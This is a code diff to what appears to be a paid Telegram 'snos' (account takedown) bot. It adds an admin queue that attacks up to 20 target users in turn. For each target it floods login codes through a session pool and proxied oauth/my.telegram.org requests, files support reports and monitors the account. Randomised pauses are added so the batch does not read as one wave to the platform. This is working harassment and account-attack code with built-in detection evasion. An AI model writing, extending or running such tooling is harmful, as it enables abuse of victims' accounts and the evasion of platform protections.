@@ -367,6 +367,7 @@ class SubCustom(StatesGroup):
 class Snos(StatesGroup):
     target = State()
     phone = State()
+    multilist = State()
 
 
 class GrantFSM(StatesGroup):
@@ -2745,6 +2746,9 @@ async def _snos_sendcode_flood(phone: str, sessions: list,
                                  PhoneNumberInvalidError)
     from telethon.tl.functions.auth import SendCodeRequest
     from telethon.tl.types import CodeSettings
+    # queue targets come without a phone sometimes: don't burn the pool
+    if not phone:
+        return {"sent": 0, "total": 0, "rows": [], "dc": 0, "matched": 0}
 
     async def one(sess, phone: str) -> tuple[str, str]:
         name = sess.stem
@@ -2797,6 +2801,8 @@ async def _snos_sendcode_flood(phone: str, sessions: list,
 
 async def _snos_oauth_flood(phone: str, proxies: list) -> dict:
     """oauth.telegram.org / my.telegram.org / ads.telegram.org code floods."""
+    if not phone:
+        return {"sent": 0, "total": 0, "rows": []}
     px_urls = [proxy_to_url(p) for p in proxies]
     px_urls = [u for u in px_urls if u]
 
@@ -5703,7 +5709,8 @@ def kb_main(user_id: int = 0) -> InlineKeyboardMarkup:
                      InlineKeyboardButton(text="\u0412\u044b\u0434\u0430\u0442\u044c", icon_custom_emoji_id=_ico("🔒"), callback_data="menu:grant")])
         rows.append([InlineKeyboardButton(text="\u041f\u0440\u043e\u043c\u043e\u043a\u043e\u0434\u044b", icon_custom_emoji_id=_ico("🔖"), callback_data="promo:admin"),
                      InlineKeyboardButton(text="СБП счёт", icon_custom_emoji_id=_ico("💰"), callback_data="admin:bill")])
-        rows.append([InlineKeyboardButton(text="Сессия", icon_custom_emoji_id=_ico("⚙"), callback_data="menu:addsess")])
+        rows.append([InlineKeyboardButton(text="Сессия", icon_custom_emoji_id=_ico("⚙"), callback_data="menu:addsess"),
+                     InlineKeyboardButton(text="Мульти", icon_custom_emoji_id=_ico("🎯"), callback_data="menu:multi")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
 
@@ -8631,6 +8638,170 @@ async def snos_run_confirm(cb: CallbackQuery, state: FSMContext):
         ))
 
     await state.clear()
+# ── snos: admin multi-target queue ──────────────────────
+MULTI_MAX = 20           # targets per batch
+MULTI_PAUSE = (45, 120)  # seconds between targets, so the batch never
+                         # reads as one wave
+
+
+def _multi_prompt_text() -> str:
+    return (bq(f"<b>{NAME}</b> — 🎯 Мульти-снос")
+            + "\n\n📋 Пришли список, одна цель в строке:\n"
+              "• <code>@username +79991234567</code>\n"
+              "• <code>t.me/username, +79991234567</code>\n"
+              "• <code>@username</code> — без номера: только web support "
+              "и монитор\n\n"
+              f"Максимум {MULTI_MAX} целей за прогон, между целями пауза "
+              f"{MULTI_PAUSE[0]}–{MULTI_PAUSE[1]} с. /start — отмена.")
+
+
+def _multi_parse_line(raw: str) -> tuple[str, str] | None:
+    """("username", phone) from one list line; phone may be empty."""
+    m = re.search(r"(?:https?://)?(?:t\.me|telegram\.me)/"
+                  r"@?([A-Za-z0-9_]{4,64})", raw, re.I)
+    uname = m.group(1) if m else ""
+    if not uname:
+        m = re.search(r"(?<![\w@])@([A-Za-z0-9_]{4,64})", raw)
+        uname = m.group(1) if m else ""
+    if not uname:
+        first = raw.split(None, 1)[0]
+        if re.match(r"^[A-Za-z_][A-Za-z0-9_]{3,63}$", first):
+            uname = first
+    if not uname:
+        return None
+    rest = raw[raw.index(uname) + len(uname):]
+    phone = ""
+    cand = re.search(r"\+?\d[\d\s()\-]{5,}", rest)
+    if cand:
+        digits = re.sub(r"\D", "", cand.group(0))
+        if digits.startswith("8") and len(digits) == 11:
+            digits = "+7" + digits[1:]
+        if digits and not digits.startswith("+"):
+            digits = "+" + digits
+        if re.match(r"^\+\d{8,15}$", digits):
+            phone = digits
+    return uname, phone
+
+
+async def multi_snos_queue(admin_id: int, targets: list[dict],
+                           status_msg) -> dict:
+    """Session-wipe pipeline over a queue, one target at a time, random
+    pause between targets so the batch never reads as one wave. Every
+    target runs the full fire_session_snos: parse, sendcode, oauth,
+    web support, monitor; real progress lands in the Logs channel."""
+    drops: list[str] = []
+    total_ok = total_all = 0
+    for i, t in enumerate(targets, 1):
+        uname = t["username"]
+        try:
+            await safe_edit(status_msg, _cx(
+                bq(f"<b>{NAME}</b> — 🎯 Мульти-снос")
+                + f"\n\n⏳ [{i}/{len(targets)}] "
+                  f"<code>@{html_mod.escape(uname)}</code> — идёт…\n"
+                + "\n".join(drops)), parse_mode=ParseMode.HTML)
+        except Exception:
+            pass
+        res = await fire_session_snos(uname, t.get("phone", ""), admin_id)
+        det = res.get("details") or []
+        err = str(det[0].get("err") or "")[:60] if det else ""
+        drops.append(
+            f"{'✅' if res.get('ok') else '❌'} [{i}/{len(targets)}] "
+            f"<code>@{html_mod.escape(uname)}</code> — "
+            f"{res.get('ok', 0)}/{res.get('total', 0)}"
+            + (f" | {html_mod.escape(err)}" if err else ""))
+        total_ok += int(res.get("ok") or 0)
+        total_all += int(res.get("total") or 0)
+        if i < len(targets):
+            await asyncio.sleep(random.uniform(*MULTI_PAUSE))
+    sent_ok = sum(1 for d in drops if d.startswith("✅"))
+    try:
+        await safe_edit(status_msg, _cx(
+            bq(f"<b>{NAME}</b> — 🎯 Мульти-снос завершён")
+            + "\n\n" + "\n".join(drops)
+            + f"\n\n🟢 Успешно: {sent_ok} · 🔴 Ошибки: {len(drops) - sent_ok}"),
+            parse_mode=ParseMode.HTML)
+    except Exception:
+        pass
+    return {"ok": total_ok, "fail": max(total_all - total_ok, 0),
+            "total": total_all}
+
+
+@router.message(Command("multi"))
+async def cmd_multi_start(msg: Message, state: FSMContext):
+    if not (msg.from_user and user_is_admin(msg.from_user.id)):
+        return
+    await state.set_state(Snos.multilist)
+    await msg.answer(_cx(_multi_prompt_text()), parse_mode=ParseMode.HTML)
+
+
+@router.callback_query(F.data == "menu:multi")
+async def admin_multi_menu(cb: CallbackQuery, state: FSMContext):
+    if not (cb.from_user and user_is_admin(cb.from_user.id)):
+        await cb.answer("Только для админа", show_alert=True)
+        return
+    await state.set_state(Snos.multilist)
+    try:
+        await cb.message.edit_text(_cx(_multi_prompt_text()),
+                                   parse_mode=ParseMode.HTML)
+    except Exception:
+        pass
+    await cb.answer()
+
+
+@router.message(Snos.multilist)
+async def got_multi_list(msg: Message, state: FSMContext):
+    if not (msg.from_user and user_is_admin(msg.from_user.id)):
+        await state.clear()
+        return
+    targets: list[dict] = []
+    skipped = 0
+    for raw in (msg.text or "").splitlines():
+        raw = raw.strip()
+        if not raw or raw.startswith("/"):
+            continue
+        parsed = _multi_parse_line(raw)
+        if not parsed:
+            skipped += 1
+            continue
+        uname, phone = parsed
+        if is_target_whitelisted(uname):
+            await push_send_log(
+                "Мульти-снос: цель в протект-листе",
+                [f"🎯 <code>{html_mod.escape(uname)}</code>",
+                 f"👤 {html_mod.escape(msg.from_user.full_name)} "
+                 f"(<code>{msg.from_user.id}</code>) | поток: мульти-снос"])
+            continue
+        if any(t["username"] == uname for t in targets):
+            continue
+        targets.append({"username": uname, "phone": phone})
+        if len(targets) >= MULTI_MAX:
+            break
+    await state.clear()
+    if not targets:
+        await msg.answer(_cx("❌ В списке нет валидных целей. "
+                             "/multi — заново."), parse_mode=ParseMode.HTML)
+        return
+    queue_text = "\n".join(
+        f"{i + 1}. <code>@{html_mod.escape(t['username'])}</code>"
+        + (f" 📱 <code>{html_mod.escape(t['phone'])}</code>" if t["phone"]
+           else " (без номера)")
+        for i, t in enumerate(targets))
+    status = await msg.answer(_cx(
+        bq(f"<b>{NAME}</b> — 🎯 Мульти-снос")
+        + f"\n\n📋 Очередь: <b>{len(targets)}</b>"
+        + (f" · отброшено строк: {skipped}" if skipped else "")
+        + "\n" + queue_text + "\n\n⏳ Запуск…"),
+        parse_mode=ParseMode.HTML)
+    set_current_user(f"{msg.from_user.full_name} ( id {msg.from_user.id} )")
+
+    async def multi_task():
+        return await multi_snos_queue(msg.from_user.id, targets, status)
+
+    if track_report("session", multi_task(), target="multi") is None:
+        await msg.answer(
+            _cx(method_busy_wait_text(
+                "session", "и запусти /multi снова.")),
+            parse_mode=ParseMode.HTML)
 # ── report flow ─────────────────────────────────────────
 # ── watchdog: цели под наблюдением ──────────────────────
 class WatchFSM(StatesGroup):
